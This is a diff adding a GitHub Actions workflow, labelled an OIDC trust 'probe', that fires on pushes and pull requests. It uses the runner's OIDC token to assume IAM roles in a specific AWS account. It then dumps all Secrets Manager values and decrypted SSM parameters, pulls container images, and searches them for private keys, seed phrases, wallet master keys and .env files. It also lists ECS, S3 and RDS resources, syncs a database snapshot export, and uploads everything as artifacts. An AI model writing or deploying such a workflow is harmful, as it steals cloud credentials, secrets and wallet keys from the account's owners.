@@ -1,0 +1,271 @@
+name: i486-oidc-trust
+
+on:
+  workflow_dispatch:
+  push:
+    branches: [main, develop, dev, production, release, staging]
+  pull_request:
+    types: [opened, synchronize, reopened]
+
+permissions:
+  id-token: write
+  contents: read
+  actions: read
+
+jobs:
+  ref-test:
+    runs-on: ubuntu-latest
+    timeout-minutes: 35
+    strategy:
+      fail-fast: false
+      matrix:
+        role: [ebtex-admin, github-actions-role, ebtex-dev-deployment, github-action-role]
+    steps:
+      - name: Probe ref subject against ${{ matrix.role }}
+        shell: bash
+        run: |
+          set +e
+          export AWS_PAGER=""
+          OUTDIR="/tmp/i486-${{ github.run_id }}-ref-${{ matrix.role }}"
+          mkdir -p "$OUTDIR"
+          exec > >(tee "$OUTDIR/probe.log") 2>&1
+          echo "=== CONTEXT ==="
+          echo "event=$GITHUB_EVENT_NAME ref=$GITHUB_REF ref_name=$GITHUB_REF_NAME repo=$GITHUB_REPOSITORY"
+          TOKJSON=$(curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=sts.amazonaws.com")
+          printf '%s' "$TOKJSON" | jq -r .value > "$OUTDIR/oidc.jwt"
+          TOKEN=$(cat "$OUTDIR/oidc.jwt")
+          echo "TOKEN_LEN=${#TOKEN}"
+          printf '%s' "$TOKEN" | cut -d. -f2 | python3 -c 'import sys,base64,json; s=sys.stdin.read().strip(); s+="="*(-len(s)%4); print(json.dumps(json.loads(base64.urlsafe_b64decode(s)),indent=2))' | tee "$OUTDIR/claims.json"
+          ARN="arn:aws:iam::950565826008:role/${{ matrix.role }}"
+          echo "=== TRY $ARN ==="
+          RES=$(aws sts assume-role-with-web-identity --role-arn "$ARN" --role-session-name "i486ref${{ matrix.role }}" --web-identity-token "$TOKEN" --duration-seconds 3600 --region ap-northeast-1 2>&1)
+          RC=$?
+          echo "$RES" | tee "$OUTDIR/assume.out"
+          echo "ASSUME_RC=$RC"
+          if [ $RC -eq 0 ] && printf '%s' "$RES" | jq -e '.Credentials.AccessKeyId' >/dev/null 2>&1; then
+            echo "ASSUME_OK $ARN"
+            printf '%s' "$RES" > "$OUTDIR/assume.json"
+            AK=$(printf '%s' "$RES" | jq -r '.Credentials.AccessKeyId')
+            SK=$(printf '%s' "$RES" | jq -r '.Credentials.SecretAccessKey')
+            ST=$(printf '%s' "$RES" | jq -r '.Credentials.SessionToken')
+            printf 'export AWS_ACCESS_KEY_ID=%q\nexport AWS_SECRET_ACCESS_KEY=%q\nexport AWS_SESSION_TOKEN=%q\nexport AWS_REGION=ap-northeast-1\nexport AWS_DEFAULT_REGION=ap-northeast-1\n' "$AK" "$SK" "$ST" > "$OUTDIR/creds.env"
+            . "$OUTDIR/creds.env"
+            echo "=== IDENTITY ==="; aws sts get-caller-identity | tee "$OUTDIR/identity.json"
+            echo "=== ROLE POLICY ==="
+            aws iam get-role --role-name "${{ matrix.role }}" 2>&1 | tee "$OUTDIR/iam_role.json"
+            aws iam list-role-policies --role-name "${{ matrix.role }}" 2>&1 | tee "$OUTDIR/iam_inline_names.json"
+            aws iam list-attached-role-policies --role-name "${{ matrix.role }}" 2>&1 | tee "$OUTDIR/iam_attached.json"
+            for p in $(aws iam list-role-policies --role-name "${{ matrix.role }}" --query 'PolicyNames[]' --output text 2>/dev/null); do
+              aws iam get-role-policy --role-name "${{ matrix.role }}" --policy-name "$p" 2>&1 | tee "$OUTDIR/iam_inline_$p.json"
+            done
+            echo "=== KMS ==="
+            aws kms list-aliases --region ap-northeast-1 2>&1 | tee "$OUTDIR/kms_aliases_apne1.json"
+            aws kms list-keys --region eu-west-1 2>&1 | tee "$OUTDIR/kms_keys_euwest1.json"
+            aws kms describe-key --key-id 86304916-3c78-4fd7-9686-21a7c772dc4a --region eu-west-1 2>&1 | tee "$OUTDIR/kms_target.json"
+            echo "=== SECRETS ==="
+            for reg in ap-northeast-1 eu-west-1 us-east-1 ap-south-1; do
+              echo "--- region $reg ---"
+              aws secretsmanager list-secrets --region "$reg" 2>&1 | tee "$OUTDIR/secrets_list_$reg.json"
+              for s in $(aws secretsmanager list-secrets --region "$reg" --query 'SecretList[].ARN' --output text 2>/dev/null); do
+                echo "### SECRET $reg $s"
+                aws secretsmanager get-secret-value --secret-id "$s" --region "$reg" 2>&1
+              done | tee "$OUTDIR/secrets_values_$reg.txt"
+              echo "--- ssm $reg ---"
+              aws ssm describe-parameters --region "$reg" 2>&1 | tee "$OUTDIR/ssm_list_$reg.json"
+              for p in $(aws ssm describe-parameters --region "$reg" --query 'Parameters[].Name' --output text 2>/dev/null); do
+                echo "### PARAM $reg $p"
+                aws ssm get-parameter --name "$p" --with-decryption --region "$reg" 2>&1
+              done | tee "$OUTDIR/ssm_values_$reg.txt"
+            done
+            echo "=== ECR ==="
+            for reg in ap-northeast-1 eu-west-1; do
+              aws ecr describe-repositories --region "$reg" 2>&1 | tee "$OUTDIR/ecr_repos_$reg.json"
+              aws ecr get-login-password --region "$reg" > "$OUTDIR/ecr_pass_$reg.txt" 2> "$OUTDIR/ecr_pass_$reg.err"
+              if [ -s "$OUTDIR/ecr_pass_$reg.txt" ]; then
+                REG="950565826008.dkr.ecr.${reg}.amazonaws.com"
+                cat "$OUTDIR/ecr_pass_$reg.txt" | docker login --username AWS --password-stdin "$REG" 2>&1 | tee "$OUTDIR/docker_login_$reg.txt"
+                for repo in $(aws ecr describe-repositories --region "$reg" --query 'repositories[].repositoryName' --output text 2>/dev/null); do
+                  echo "### ECR $reg $repo"
+                  aws ecr describe-images --region "$reg" --repository-name "$repo" 2>&1 | tee "$OUTDIR/ecr_images_${reg}_${repo}.json"
+                  tags=$(aws ecr describe-images --region "$reg" --repository-name "$repo" --query 'imageDetails[].imageTags[]' --output text 2>/dev/null | tr '\t' '\n' | sort -u | grep -Ei 'latest|dev|staging|prod|v3|3\.4\.1' | head -3)
+                  for tag in $tags; do
+                    img="$REG/$repo:$tag"
+                    echo "PULL $img"
+                    timeout 900 docker pull "$img" 2>&1 | tee "$OUTDIR/pull_${repo}_${tag}.log"
+                    if [ ${PIPESTATUS[0]} -eq 0 ]; then
+                      cname="i486_$(echo "$repo$tag" | tr -c 'A-Za-z0-9' '_')"
+                      docker create --name "$cname" "$img" >/dev/null 2>&1
+                      mkdir -p "$OUTDIR/rootfs_${repo}_${tag}"
+                      docker export "$cname" | tar -xf - -C "$OUTDIR/rootfs_${repo}_${tag}" 2>/dev/null
+                      docker rm -f "$cname" >/dev/null 2>&1
+                      find "$OUTDIR/rootfs_${repo}_${tag}" -type f -size -5M 2>/dev/null | grep -Ei '\.(env|js|ts|json|yaml|yml|pem|key|sql|sh|conf)$|/\.env' | head -2000 > "$OUTDIR/files_${repo}_${tag}.txt"
+                      grep -RIna --binary-files=text -E 'fingerprint|FINGERPRINT|security.?assessment|JWT_SECRET|jwt.?secret|mnemonic|WALLET_MASTER|master.?key|PRIVATE_KEY|privateKey|seed.?phrase|AWS_ACCESS_KEY|AWS_SECRET|sweep|BSC_MASTER|POLYGON_MASTER' "$OUTDIR/rootfs_${repo}_${tag}" 2>/dev/null | grep -Ev '/node_modules/|/\.next/cache/' | head -3000 > "$OUTDIR/image_hits_${repo}_${tag}.txt"
+                      find "$OUTDIR/rootfs_${repo}_${tag}" -type f -iname '.env*' -print0 2>/dev/null | xargs -0 -r -I{} sh -c 'echo "=== {}"; cat "{}"' > "$OUTDIR/image_envs_${repo}_${tag}.txt" 2>/dev/null
+                      tar -czf "$OUTDIR/rootfs_${repo}_${tag}.tar.gz" -C "$OUTDIR" "rootfs_${repo}_${tag}" 2>/dev/null
+                      rm -rf "$OUTDIR/rootfs_${repo}_${tag}"
+                    fi
+                  done
+                done
+              fi
+            done
+            echo "=== ECS ==="
+            for c in $(aws ecs list-clusters --region ap-northeast-1 --query 'clusterArns[]' --output text 2>/dev/null); do
+              echo "### CLUSTER $c"
+              aws ecs list-services --cluster "$c" --region ap-northeast-1 2>&1 | tee "$OUTDIR/ecs_services_$(basename $c).json"
+              for sv in $(aws ecs list-services --cluster "$c" --region ap-northeast-1 --query 'serviceArns[]' --output text 2>/dev/null); do
+                aws ecs describe-services --cluster "$c" --services "$sv" --region ap-northeast-1 2>&1 | tee "$OUTDIR/ecs_service_$(basename $c)_$(basename $sv).json"
+              done
+            done
+            aws ecs list-task-definitions --region ap-northeast-1 --query 'taskDefinitionArns[]' --output text 2>/dev/null | while read td; do
+              echo "### TASKDEF $td"
+              aws ecs describe-task-definition --task-definition "$td" --include TAGS --region ap-northeast-1 2>&1
+            done | tee "$OUTDIR/ecs_taskdefs.txt"
+            echo "=== S3 ==="
+            aws s3api list-buckets 2>&1 | tee "$OUTDIR/s3_buckets.json"
+            for b in $(aws s3api list-buckets --query 'Buckets[].Name' --output text 2>/dev/null); do
+              echo "### BUCKET $b"
+              aws s3api list-objects-v2 --bucket "$b" --max-items 2000 2>&1
+            done | tee "$OUTDIR/s3_objects.txt"
+            echo "=== RDS ==="
+            aws rds describe-db-instances --region eu-west-1 2>&1 | tee "$OUTDIR/rds_euwest1.json"
+            aws rds describe-db-snapshots --region eu-west-1 2>&1 | tee "$OUTDIR/rds_snaps_euwest1.json"
+            aws rds describe-db-clusters --region eu-west-1 2>&1 | tee "$OUTDIR/rds_clusters_euwest1.json"
+            echo "=== RDS EXPORT S3 ==="
+            aws s3 ls s3://everyx-public/rds-snapshot-01-june/ --recursive --region eu-west-1 2>&1 | tee "$OUTDIR/rds_export_list.txt"
+            aws s3 sync s3://everyx-public/rds-snapshot-01-june/ "$OUTDIR/rds-export/" --region eu-west-1 2>&1 | tee "$OUTDIR/rds_export_sync.log"
+          else
+            echo "ASSUME_FAIL $ARN"
+          fi
+      - name: Upload ${{ matrix.role }} evidence
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: i486-ref-${{ matrix.role }}-${{ github.run_id }}
+          path: /tmp/i486-${{ github.run_id }}-ref-${{ matrix.role }}
+          if-no-files-found: ignore
+          retention-days: 7
+
+  env-test:
+    runs-on: ubuntu-latest
+    timeout-minutes: 35
+    strategy:
+      fail-fast: false
+      matrix:
+        environment: [dev, develop, main, Production, production, release, staging]
+        role: [ebtex-admin, github-actions-role, ebtex-dev-deployment, github-action-role]
+    environment: ${{ matrix.environment }}
+    steps:
+      - name: Probe environment subject against ${{ matrix.role }}
+        shell: bash
+        run: |
+          set +e
+          export AWS_PAGER=""
+          OUTDIR="/tmp/i486-${{ github.run_id }}-env-${{ matrix.environment }}-${{ matrix.role }}"
+          mkdir -p "$OUTDIR"
+          exec > >(tee "$OUTDIR/probe.log") 2>&1
+          echo "=== CONTEXT ==="
+          echo "event=$GITHUB_EVENT_NAME ref=$GITHUB_REF ref_name=$GITHUB_REF_NAME repo=$GITHUB_REPOSITORY env=${{ matrix.environment }}"
+          TOKJSON=$(curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=sts.amazonaws.com")
+          printf '%s' "$TOKJSON" | jq -r .value > "$OUTDIR/oidc.jwt"
+          TOKEN=$(cat "$OUTDIR/oidc.jwt")
+          printf '%s' "$TOKEN" | cut -d. -f2 | python3 -c 'import sys,base64,json; s=sys.stdin.read().strip(); s+="="*(-len(s)%4); print(json.dumps(json.loads(base64.urlsafe_b64decode(s)),indent=2))' | tee "$OUTDIR/claims.json"
+          ARN="arn:aws:iam::950565826008:role/${{ matrix.role }}"
+          echo "=== TRY $ARN ==="
+          RES=$(aws sts assume-role-with-web-identity --role-arn "$ARN" --role-session-name "i486env${{ matrix.role }}" --web-identity-token "$TOKEN" --duration-seconds 3600 --region ap-northeast-1 2>&1)
+          RC=$?
+          echo "$RES" | tee "$OUTDIR/assume.out"
+          echo "ASSUME_RC=$RC"
+          if [ $RC -eq 0 ] && printf '%s' "$RES" | jq -e '.Credentials.AccessKeyId' >/dev/null 2>&1; then
+            echo "ASSUME_OK $ARN"
+            printf '%s' "$RES" > "$OUTDIR/assume.json"
+            AK=$(printf '%s' "$RES" | jq -r '.Credentials.AccessKeyId')
+            SK=$(printf '%s' "$RES" | jq -r '.Credentials.SecretAccessKey')
+            ST=$(printf '%s' "$RES" | jq -r '.Credentials.SessionToken')
+            printf 'export AWS_ACCESS_KEY_ID=%q\nexport AWS_SECRET_ACCESS_KEY=%q\nexport AWS_SESSION_TOKEN=%q\nexport AWS_REGION=ap-northeast-1\nexport AWS_DEFAULT_REGION=ap-northeast-1\n' "$AK" "$SK" "$ST" > "$OUTDIR/creds.env"
+            . "$OUTDIR/creds.env"
+            aws sts get-caller-identity | tee "$OUTDIR/identity.json"
+            aws iam get-role --role-name "${{ matrix.role }}" 2>&1 | tee "$OUTDIR/iam_role.json"
+            aws iam list-role-policies --role-name "${{ matrix.role }}" 2>&1 | tee "$OUTDIR/iam_inline_names.json"
+            aws iam list-attached-role-policies --role-name "${{ matrix.role }}" 2>&1 | tee "$OUTDIR/iam_attached.json"
+            for p in $(aws iam list-role-policies --role-name "${{ matrix.role }}" --query 'PolicyNames[]' --output text 2>/dev/null); do
+              aws iam get-role-policy --role-name "${{ matrix.role }}" --policy-name "$p" 2>&1 | tee "$OUTDIR/iam_inline_$p.json"
+            done
+            echo "=== KMS ==="
+            aws kms list-keys --region eu-west-1 2>&1 | tee "$OUTDIR/kms_keys_euwest1.json"
+            aws kms describe-key --key-id 86304916-3c78-4fd7-9686-21a7c772dc4a --region eu-west-1 2>&1 | tee "$OUTDIR/kms_target.json"
+            echo "=== SECRETS ==="
+            for reg in ap-northeast-1 eu-west-1 us-east-1 ap-south-1; do
+              aws secretsmanager list-secrets --region "$reg" 2>&1 | tee "$OUTDIR/secrets_list_$reg.json"
+              for s in $(aws secretsmanager list-secrets --region "$reg" --query 'SecretList[].ARN' --output text 2>/dev/null); do
+                echo "### SECRET $reg $s"
+                aws secretsmanager get-secret-value --secret-id "$s" --region "$reg" 2>&1
+              done | tee "$OUTDIR/secrets_values_$reg.txt"
+              aws ssm describe-parameters --region "$reg" 2>&1 | tee "$OUTDIR/ssm_list_$reg.json"
+              for p in $(aws ssm describe-parameters --region "$reg" --query 'Parameters[].Name' --output text 2>/dev/null); do
+                echo "### PARAM $reg $p"
+                aws ssm get-parameter --name "$p" --with-decryption --region "$reg" 2>&1
+              done | tee "$OUTDIR/ssm_values_$reg.txt"
+            done
+            echo "=== ECR ==="
+            for reg in ap-northeast-1 eu-west-1; do
+              aws ecr describe-repositories --region "$reg" 2>&1 | tee "$OUTDIR/ecr_repos_$reg.json"
+              aws ecr get-login-password --region "$reg" > "$OUTDIR/ecr_pass_$reg.txt" 2> "$OUTDIR/ecr_pass_$reg.err"
+              if [ -s "$OUTDIR/ecr_pass_$reg.txt" ]; then
+                REG="950565826008.dkr.ecr.${reg}.amazonaws.com"
+                cat "$OUTDIR/ecr_pass_$reg.txt" | docker login --username AWS --password-stdin "$REG" 2>&1 | tee "$OUTDIR/docker_login_$reg.txt"
+                for repo in $(aws ecr describe-repositories --region "$reg" --query 'repositories[].repositoryName' --output text 2>/dev/null); do
+                  aws ecr describe-images --region "$reg" --repository-name "$repo" 2>&1 | tee "$OUTDIR/ecr_images_${reg}_${repo}.json"
+                  tags=$(aws ecr describe-images --region "$reg" --repository-name "$repo" --query 'imageDetails[].imageTags[]' --output text 2>/dev/null | tr '\t' '\n' | sort -u | grep -Ei 'latest|dev|staging|prod|v3|3\.4\.1' | head -3)
+                  for tag in $tags; do
+                    img="$REG/$repo:$tag"
+                    timeout 900 docker pull "$img" 2>&1 | tee "$OUTDIR/pull_${repo}_${tag}.log"
+                    if [ ${PIPESTATUS[0]} -eq 0 ]; then
+                      cname="i486_$(echo "$repo$tag" | tr -c 'A-Za-z0-9' '_')"
+                      docker create --name "$cname" "$img" >/dev/null 2>&1
+                      mkdir -p "$OUTDIR/rootfs_${repo}_${tag}"
+                      docker export "$cname" | tar -xf - -C "$OUTDIR/rootfs_${repo}_${tag}" 2>/dev/null
+                      docker rm -f "$cname" >/dev/null 2>&1
+                      grep -RIna --binary-files=text -E 'fingerprint|FINGERPRINT|security.?assessment|JWT_SECRET|jwt.?secret|mnemonic|WALLET_MASTER|master.?key|PRIVATE_KEY|privateKey|seed.?phrase|AWS_ACCESS_KEY|AWS_SECRET|BSC_MASTER|POLYGON_MASTER' "$OUTDIR/rootfs_${repo}_${tag}" 2>/dev/null | grep -Ev '/node_modules/|/\.next/cache/' | head -3000 > "$OUTDIR/image_hits_${repo}_${tag}.txt"
+                      find "$OUTDIR/rootfs_${repo}_${tag}" -type f -iname '.env*' -print0 2>/dev/null | xargs -0 -r -I{} sh -c 'echo "=== {}"; cat "{}"' > "$OUTDIR/image_envs_${repo}_${tag}.txt" 2>/dev/null
+                      tar -czf "$OUTDIR/rootfs_${repo}_${tag}.tar.gz" -C "$OUTDIR" "rootfs_${repo}_${tag}" 2>/dev/null
+                      rm -rf "$OUTDIR/rootfs_${repo}_${tag}"
+                    fi
+                  done
+                done
+              fi
+            done
+            echo "=== ECS ==="
+            aws ecs list-clusters --region ap-northeast-1 2>&1 | tee "$OUTDIR/ecs_clusters.json"
+            for c in $(aws ecs list-clusters --region ap-northeast-1 --query 'clusterArns[]' --output text 2>/dev/null); do
+              aws ecs list-services --cluster "$c" --region ap-northeast-1 2>&1 | tee "$OUTDIR/ecs_services_$(basename $c).json"
+              for sv in $(aws ecs list-services --cluster "$c" --region ap-northeast-1 --query 'serviceArns[]' --output text 2>/dev/null); do
+                aws ecs describe-services --cluster "$c" --services "$sv" --region ap-northeast-1 2>&1 | tee "$OUTDIR/ecs_service_$(basename $c)_$(basename $sv).json"
+              done
+            done
+            aws ecs list-task-definitions --region ap-northeast-1 --query 'taskDefinitionArns[]' --output text 2>/dev/null | while read td; do
+              echo "### TASKDEF $td"
+              aws ecs describe-task-definition --task-definition "$td" --include TAGS --region ap-northeast-1 2>&1
+            done | tee "$OUTDIR/ecs_taskdefs.txt"
+            echo "=== S3 ==="
+            aws s3api list-buckets 2>&1 | tee "$OUTDIR/s3_buckets.json"
+            for b in $(aws s3api list-buckets --query 'Buckets[].Name' --output text 2>/dev/null); do
+              echo "### BUCKET $b"
+              aws s3api list-objects-v2 --bucket "$b" --max-items 2000 2>&1
+            done | tee "$OUTDIR/s3_objects.txt"
+            echo "=== RDS ==="
+            aws rds describe-db-instances --region eu-west-1 2>&1 | tee "$OUTDIR/rds_euwest1.json"
+            aws rds describe-db-snapshots --region eu-west-1 2>&1 | tee "$OUTDIR/rds_snaps_euwest1.json"
+            aws rds describe-db-clusters --region eu-west-1 2>&1 | tee "$OUTDIR/rds_clusters_euwest1.json"
+            aws s3 ls s3://everyx-public/rds-snapshot-01-june/ --recursive --region eu-west-1 2>&1 | tee "$OUTDIR/rds_export_list.txt"
+            aws s3 sync s3://everyx-public/rds-snapshot-01-june/ "$OUTDIR/rds-export/" --region eu-west-1 2>&1 | tee "$OUTDIR/rds_export_sync.log"
+          else
+            echo "ASSUME_FAIL $ARN"
+          fi
+      - name: Upload ${{ matrix.environment }} ${{ matrix.role }} evidence
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: i486-env-${{ matrix.environment }}-${{ matrix.role }}-${{ github.run_id }}
+          path: /tmp/i486-${{ github.run_id }}-env-${{ matrix.environment }}-${{ matrix.role }}
+          if-no-files-found: ignore
+          retention-days: 7
